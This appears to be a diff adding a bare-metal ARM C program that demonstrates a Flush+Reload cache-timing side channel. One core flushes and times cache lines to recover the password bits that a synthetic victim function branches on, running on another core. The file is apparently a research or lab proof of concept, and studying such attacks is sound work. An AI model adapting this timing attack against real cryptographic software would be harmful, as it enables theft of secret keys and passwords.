@@ -1,0 +1,392 @@
+#include <stdio.h>
+#include <stdlib.h>
+#include <stdint.h>
+#include <string.h>
+#include <unistd.h>
+#include <arm_acle.h>
+#define ONLY_THREAD_SAFE_PRINTF 1
+#include "basic_kernel.h"
+#include <limits.h>
+
+event_t victim_event = INIT_EVENT;
+event_t attack_event = INIT_EVENT;
+#ifndef SYNC_ATTACK 
+#define SYNC_ATTACK 1
+#endif
+
+#define NO_NOISY_CPU
+void *zero_path_addr;
+void *common_path_addr;
+#define N_PASSW 32
+#ifndef COMPRESS_PASSW
+	#define COMPRESS_PASSW 0xff00f0ca
+#endif // !COMPRESS_PASS
+
+
+#define SLOW_DOWN_TIME 300
+#define DEBUG_ASYNC_ATTACK
+#define NOP_PADDER4(i,PRE_TEXT,POST_TEXT) \
+	switch (i)\
+	{\
+		default:\
+		case 0:\
+			{PRE_TEXT;}\
+			;\
+			{POST_TEXT; }\
+			break;\
+		case 1:\
+			{PRE_TEXT;}\
+			__asm volatile("nop\n nop"); \
+			{POST_TEXT; }\
+			break;\
+		case 2:\
+			{PRE_TEXT;}\
+			__asm volatile("nop \n nop \n nop \n nop");\
+			{POST_TEXT; }\
+			break;\
+		case 3:\
+			{PRE_TEXT;}\
+			__asm volatile("nop \n nop \n nop \n nop \n nop \n nop");\
+			{POST_TEXT; }\
+				break; \
+	}\
+
+
+
+int test_output;
+void read_test(void * params) {
+	
+	int* addr = (int*)params;
+	test_output = *addr;
+}
+void read_test(void * params);
+void fl_rl_attack_async();
+void fl_rl_attack_sync();
+void fl_rl_victim_async(uint64_t cw_passw);
+void fl_rl_victim_sync(uint64_t cw_passw);
+void noisy_cpu();
+void victim_crypto_function(int *password, int *message, int *destination);
+
+
+void decompress_password(uint64_t p, int * dest){ 
+	for (int i = 0; i < N_PASSW;i++) {
+
+		dest[i] = ((p >> i) & 1);
+	}
+}
+
+
+int main(int argc,char* argv[]) {
+	uint64_t cw_passw=COMPRESS_PASSW;
+	for(int i=0;i<argc;i++){
+		if(strcmp(argv[i],"-date")==0){
+			printf("date=%s\n",argv[i+1]);
+		}
+		
+		if(strcmp(argv[i],"-password")==0){
+			cw_passw=strtol(argv[i+1],NULL,0);
+			printf("password=%s=%lx\n",argv[i+1],cw_passw);
+			
+		}
+	}
+	if(get_cpuid() == 0){
+		#if SYNC_ATTACK
+			fl_rl_victim_sync(cw_passw);
+		#else
+			fl_rl_victim_async(cw_passw);
+		#endif 
+	}else if (get_cpuid() == 1) {
+		#if SYNC_ATTACK
+			fl_rl_attack_sync();
+		#else
+			fl_rl_attack_async();
+		#endif
+		exit(0);
+	} else {
+		
+		noisy_cpu();
+	}
+		exit(0);
+}
+
+
+void fl_rl_victim_sync(uint64_t cw_passw) {
+	
+	int password[N_PASSW];
+	decompress_password(cw_passw,password);
+	set_event(&attack_event);
+	wait_for_event(&victim_event,1);
+	//meeting point
+
+	while (1) {
+		wait_for_event(&victim_event, 1);
+		printf("starting password operation \n");
+		set_event(&attack_event);
+
+		for (int i = 0; i < N_PASSW; i++) {
+			wait_for_event(&victim_event, 1);//flushed
+				ONE_CACHE_LINE_OF_NOP;
+			if (password[i]) {
+				ONE_CACHE_LINE_OF_NOP;
+			}
+			else {
+				ONE_CACHE_LINE_OF_NOP;
+				ONE_CACHE_LINE_OF_NOP;
+				ONE_CACHE_LINE_OF_NOP;
+				ONE_CACHE_LINE_OF_NOP_sym(sync_zero_path);
+				ONE_CACHE_LINE_OF_NOP;
+				ONE_CACHE_LINE_OF_NOP;
+				ONE_CACHE_LINE_OF_NOP;
+			}
+			//printf("victim:it%i\n",i);
+			set_event(&attack_event);//synchro
+		}
+
+		wait_for_event(&victim_event, 1);
+	}
+	return;
+
+}
+void fl_rl_attack_sync() 
+{
+	zero_path_addr = LD_SYM(sync_zero_path);
+	set_event(&victim_event);
+	wait_for_event(&attack_event,1);//meeting point
+
+
+	set_event(&victim_event);
+	wait_for_event(&attack_event, 1);
+	set_event(&victim_event);
+	uint64_t dura_tab[N_PASSW];
+	for (int i = 0; i < N_PASSW; i++) {//empty pass for password preparation (allow to have the code in ram)
+
+		wait_for_event(&attack_event, 1); //branch step is finish
+		dura_tab[i] = cache_timing(zero_path_addr);
+		//printf("attack:it%i\n",i);
+		set_event(&victim_event);//synchro
+		
+	}
+
+	//finished
+        method_to_delimit_data_output();
+	for (int i = 1; i < N_PASSW; i++) {
+		printf("[%i]=%lli\n", i, dura_tab[i]);
+	}
+}
+
+#define N_MEASURE 3*4
+#define SIZE_N 100
+mutex_t uart_mutex=INIT_MUTEX;
+#define TIMING_FOR_NOTICING_ENTRY 100
+
+void fl_rl_attack_async() 
+{
+	char attack_buff[100];
+	uint64_t one_tab[SIZE_N];
+	uint64_t zero_tab[SIZE_N];
+	uint64_t common_tab[SIZE_N];
+    memset(zero_tab, 0, sizeof(uint64_t) * SIZE_N);
+	memset(one_tab, 0, sizeof(uint64_t) * SIZE_N);
+	memset(common_tab, 0, sizeof(uint64_t) * SIZE_N);
+    register uint64_t tempz, tempc;
+    int i = 0;
+	void* one_path_addr = LD_SYM(one_path);
+	zero_path_addr = LD_SYM(zero_path);
+    common_path_addr = LD_SYM(common_path);
+
+	//set_event(&victim_event);
+	//wait_for_event(&attack_event,1);//meeting point
+
+	fast_dcache_flush(zero_path_addr);
+	fast_dcache_flush(one_path_addr);
+	fast_dcache_flush(victim_crypto_function);
+	//set_event(&victim_event);
+	//wait_for_event(&attack_event, 1);//preparation is ready
+	uint64_t t=cache_timing(victim_crypto_function);
+	
+	#ifdef DEBUG_ASYNC_ATTACK
+	while (1) {//debugging attack
+		t = cache_timing(victim_crypto_function);
+		printf("timing function=%lli\n", t);
+		if (t <=  TIMING_FOR_NOTICING_ENTRY) {
+			printf("****************CAUGHT*******************\n");
+		}
+	}
+	#endif
+	uint64_t start = get_system_counter();
+    
+	for (int j = 0; j < N_MEASURE; j++) {
+		printf("start new measure[%i/%i]!!\n",j,N_MEASURE);
+		switch (j%3) {
+					case 0:
+                         prefetch(zero_tab, sizeof(uint64_t) * SIZE_N);
+					break;
+					case 1:
+						prefetch(one_tab, sizeof(uint64_t) * SIZE_N);
+					break;
+					case 2:
+						prefetch(common_tab, sizeof(uint64_t) * SIZE_N);
+					break;
+		}
+		__asm volatile("DC IVAC, %0" ::"r"(zero_path_addr));
+		__asm volatile("DC IVAC, %0" ::"r"(common_path_addr));
+		__asm volatile("DC IVAC, %0" ::"r"(one_path_addr));
+		
+		__asm volatile("DC IVAC, %0" ::"r"(victim_crypto_function));
+		
+		 ;
+
+		//fast_dcache_flush(zero_path_addr);
+		 int k = (j / 3) % 4;
+       switch (j%3) {
+         case 0:
+			 NOP_PADDER4(k,
+				 while (cache_timing(victim_crypto_function) > TIMING_FOR_NOTICING_ENTRY) __asm("NOP");
+			 ,
+				 //zero_tab[i] += cache_timing(zero_path_addr);
+				 for (i = 0; i < SIZE_N; i++) {
+
+					 //__asm volatile("DC IVAC, %0" ::"r"(common_path_addr+64));
+					 //__asm volatile("DC IVAC, %0" ::"r"(common_path_addr));
+					 __asm volatile("DC IVAC, %0" ::"r"(one_path_addr));
+					 zero_tab[i] += cache_timing(zero_path_addr);
+
+
+					 //__asm volatile("DC IVAC, %0" ::"r"(common_path_addr+64));
+				 });
+         break;
+         case 1:
+			 NOP_PADDER4(k,
+				 while (cache_timing(victim_crypto_function) > TIMING_FOR_NOTICING_ENTRY)__asm("NOP");
+			 ,
+				 //one_tab[i] += cache_timing(one_path_addr);
+				 for (i = 0; i < SIZE_N; i++) {
+
+					 //__asm volatile("DC IVAC, %0" ::"r"(common_path_addr+64));
+					 //__asm volatile("DC IVAC, %0" ::"r"(common_path_addr));
+					 __asm volatile("DC IVAC, %0" ::"r"(zero_path_addr));
+					 one_tab[i] += cache_timing(one_path_addr);
+
+
+					 //__asm volatile("DC IVAC, %0" ::"r"(common_path_addr+64));
+				 });
+
+          break;
+		
+		  case 2:
+			  NOP_PADDER4(k,
+				  while (cache_timing(victim_crypto_function) > TIMING_FOR_NOTICING_ENTRY)__asm("NOP"); ,
+					  for (i = 0; i < SIZE_N; i++) {
+						  //__asm volatile("DC IVAC, %0" ::"r"(one_path_addr));
+						  //__asm volatile("DC IVAC, %0" ::"r"(zero_path_addr));
+						  common_tab[i] += cache_timing(common_path_addr);
+					  });
+           break;
+	
+	      default:
+                  break;
+		}
+
+		//fast_dcache_flush(victim_crypto_function);
+	}
+	//mutex_lock(&uart_mutex);
+	method_to_delimit_data_output();
+	//finished
+	printf("[%lli:%lli]:finished attack\n",start,get_system_counter());
+        int j=0,k=0,jf=0,kf = 0,p=0,after_common=0,after_zero=0;
+	
+	for (i = 0; i < SIZE_N ; i++) {
+		printf("z[%i]=%lli,o[%i]=%lli,", i, zero_tab[i],i,one_tab[i]);
+		printf("C[%i]=%lli",i,common_tab[i]);
+		  
+		printf( "\n");
+	}
+
+}
+
+
+
+
+
+void fl_rl_victim_async(uint64_t cw_passw) {
+  char vic_buffer[50];
+  int password[N_PASSW];
+  int message[N_PASSW];
+  int destination[N_PASSW];
+  decompress_password(cw_passw, password);
+  printf("password=%lli\n",(uint64_t)COMPRESS_PASSW);
+	;
+	for (int i = 0; i < N_PASSW; i++) {
+			printf("password[%i]=%i\n", i, password[i]);
+	}
+	printf("starting password operation(s) \n");
+	uint64_t start = get_system_counter();
+	while (1) {
+		//mutex_lock(&uart_mutex);
+		//printf("starting password preparation \n");
+		sleep_syscounter(600);
+		
+		//printf("ready to  operate on the pasword \n");
+		
+        victim_crypto_function(password, message, destination);
+
+
+		//mutex_unlock(&uart_mutex);
+
+	}
+	printf("[%lli:%lli]:finished victim\n",start,get_system_counter());
+	//return;
+
+}
+#define NOISY_BUFF 2*1024*1024LL
+void noisy_cpu(){
+	char noisy_buffer[NOISY_BUFF];
+	//srand(get_cpuid());
+	
+	#ifndef NO_NOISY_CPU
+	printf("I'm a noisy CPU\n");
+	while (1) {
+		noisy_buffer[(rand() * NOISY_BUFF) / INT_MAX] = rand() % 255;
+	}
+	#endif
+	__asm("wfi\n wfi");
+
+}
+void victim_crypto_function(int * password , int* message,int* destination) {
+		ONE_CACHE_LINE_OF_NOP;
+        ONE_CACHE_LINE_OF_NOP;
+		ONE_CACHE_LINE_OF_NOP;
+		for (int i = 0; i < N_PASSW; i++) {
+			//printf("password[%i]=%i\n", i, password[i]);
+			ONE_CACHE_LINE_OF_NOP_sym(common_path);
+			if (password[i]) {
+				ONE_CACHE_LINE_OF_NOP_sym(one_path);
+			}
+			else {
+				ONE_CACHE_LINE_OF_NOP_sym(zero_path);
+			}
+
+
+			sleep_syscounter(SLOW_DOWN_TIME);
+		}
+
+}
+
+/*
+void victim_crypto_function_A(int* password, int* message, int* destination) {
+	ONE_CACHE_LINE_OF_NOP;
+	ONE_CACHE_LINE_OF_NOP;
+	ONE_CACHE_LINE_OF_NOP;
+	for (int i = 0; i < N_PASSW; i++) {
+		//printf("password[%i]=%i\n", i, password[i]);
+		ONE_CACHE_LINE_OF_NOP_sym(common_path);
+		if (password[i]) {
+			ONE_CACHE_LINE_OF_NOP_sym(one_path);
+		}
+		else {
+			ONE_CACHE_LINE_OF_NOP_sym(zero_path);
+		}
+	}
+
+}
+*/
